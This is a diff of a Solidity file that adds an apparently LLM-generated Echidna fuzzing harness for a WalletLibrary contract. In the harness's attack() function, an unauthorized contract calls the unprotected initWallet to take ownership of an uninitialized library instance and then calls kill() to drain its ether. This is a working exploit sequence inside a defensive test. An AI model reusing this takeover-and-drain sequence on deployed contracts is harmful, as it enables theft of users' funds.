@@ -418,36 +418,60 @@ contract WalletLibrary is WalletEvents {
 // ===== AUTO-GENERATED ECHIDNA HARNESS (LLM) =====
 // [pragma removed -- file already declares one]
 
-contract WalletLibraryDeployer {
+contract WalletDeployer {
     WalletLibrary public target;
-    constructor() public {
+    constructor() public payable {
         target = new WalletLibrary();
+        // fund the wallet library instance from the "legitimate" deployer,
+        // simulating funds sent to the wallet before initialization completes.
+        if (msg.value > 0) {
+            address(target).call.value(msg.value)();
+        }
     }
 }
 
 contract EchidnaHarness {
     WalletLibrary public target;
+    uint public funded;
 
     constructor() public payable {
-        WalletLibraryDeployer d = new WalletLibraryDeployer();
+        // Deploy the target through a helper so the "legitimate" deployer
+        // is a different address than this harness (the attacker).
+        WalletDeployer d = (new WalletDeployer).value(5 ether)();
         target = d.target();
+        funded = 5 ether;
 
-        // SETUP: the library must be uninitialized and the harness must NOT
-        // already be an owner before we attempt the exploit.
+        // Prove preconditions: target is not yet initialized (no owners set)
+        // and it holds third-party funds that an unauthorized actor could steal.
         require(target.m_numOwners() == 0, "SETUP: already initialized");
+        require(address(target).balance >= funded, "SETUP: no third-party funds");
         require(target.isOwner(address(this)) == false, "SETUP: harness already owner");
     }
 
+    // Attacker seizes ownership of the uninitialized wallet library instance
+    // via the unprotected initWallet/initMultiowned functions, then uses the
+    // freshly-granted ownership to kill the wallet and steal its funds.
     function attack() public {
-        // Unauthorized caller (harness) directly calls initWallet on the
-        // WalletLibrary. only_uninitialized only checks m_numOwners > 0,
-        // it does NOT check who is calling -- so any external account can
-        // seize ownership of the library contract.
-        address[] memory owners = new address[](0);
+        address[] memory owners = new address[](1);
+        owners[0] = address(this);
+
+        // initWallet only guards against re-initialization (only_uninitialized),
+        // NOT against being called by an unauthorized (non-deployer) account.
         target.initWallet(owners, 1, 0);
 
-        // Invariant: an unauthorized caller must never become an owner of
-        // the wallet library via a direct, unprotected init call.
-        assert(target.isOwner(address(this)) == false);
+        // Now this contract is registered as an owner with m_required == 1.
+        assert(target.isOwner(address(this)) == true);
+
+        // With required == 1, a single confirmation from the attacker
+        // is enough to pass onlymanyowners and execute kill().
+        target.kill(address(this));
     }
+
+    // Oracle: an unauthorized actor should never be able to seize ownership
+    // and drain the wallet's funds via initWallet + kill.
+    function checkFunds() public {
+        assert(address(target).balance >= funded);
+    }
+
+    function() public payable {}
 }
